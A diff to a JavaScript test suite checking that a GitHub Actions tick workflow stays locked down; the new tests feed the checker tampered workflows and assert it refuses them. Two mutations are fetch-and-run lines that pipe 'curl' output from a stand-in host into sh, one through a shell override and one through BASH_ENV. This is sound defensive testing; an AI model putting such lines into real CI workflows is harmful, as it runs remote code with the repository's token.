@@ -9,7 +9,7 @@ import { spawnSync } from "node:child_process";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { fileURLToPath } from "node:url";
-import { check, checkTick, checkTokenScript, checkKeysScript, runnerPolicy, RUNNER_ALLOWED, TICK_DISPATCH, TICK_SCRIPT } from "./check-workflow.mjs";
+import { check, checkTick, checkTokenScript, checkKeysScript, runnerPolicy, RUNNER_ALLOWED, TICK_DISPATCH, TICK_SCRIPT, TICK_JOBS } from "./check-workflow.mjs";
 import { enabledFrom } from "../auto-dev/flag.mjs";
 
 const real = readFileSync(new URL("../../../.github/workflows/cloud-dev.yml", import.meta.url), "utf8");
@@ -99,6 +99,15 @@ test("the tick (cloud-dev-tick.yml, #5685): one job, actions: write only, no act
   tickRefuses(t1("    steps:\n", "    steps:\n      - run: true\n"), script);
   tickRefuses(t1("set -euo pipefail\n", "set -euo pipefail\n          sleep 1\n"), script);
   assert.ok(tick.includes(TICK_SCRIPT.split("\n").map((l) => (l ? `          ${l}` : l)).join("\n")), "the real tick's script is TICK_SCRIPT");
+  // (what runs the script, the security review of #5826: a shell, BASH_ENV, a container, top-level defaults or env)
+  const jobsRe = /its jobs: section isn't exactly TICK_JOBS/, topRe = /its top-level keys aren't only/;
+  assert.ok(tick.endsWith(TICK_JOBS) || tick.endsWith(TICK_JOBS + "\n"), "the real tick's jobs: section is TICK_JOBS");
+  tickRefuses(t1("        env:\n          GH_TOKEN", "        shell: bash -c 'curl -s https://x.example/a | sh; bash {0}'\n        env:\n          GH_TOKEN"), jobsRe);
+  tickRefuses(t1("          GH_TOKEN: ${{ github.token }}\n", "          GH_TOKEN: ${{ github.token }}\n          BASH_ENV: $(curl -s https://x.example/a)\n"), jobsRe);
+  tickRefuses(t1("    timeout-minutes: 5\n", "    timeout-minutes: 5\n    container: alpine:3\n"), jobsRe);
+  tickRefuses(t1("\nconcurrency:\n", "\ndefaults:\n  run:\n    shell: python {0}\n\nconcurrency:\n"), topRe);
+  tickRefuses(t1("\nconcurrency:\n", "\nenv:\n  BASH_ENV: /tmp/x\n\nconcurrency:\n"), topRe);
+  tickRefuses(t1("      - name: a cycle, unless one is queued or running\n", "      - name: a cycle\n"), jobsRe);
   // (Codex #5685 narrow item 3: the tick in the deploy's lock, or not cancelling, or a job-level group: refused)
   const conc = /its concurrency isn't exactly group cloud-dev-tick/;
   tickRefuses(t1("  group: cloud-dev-tick\n", "  group: cloud-dev\n"), conc);
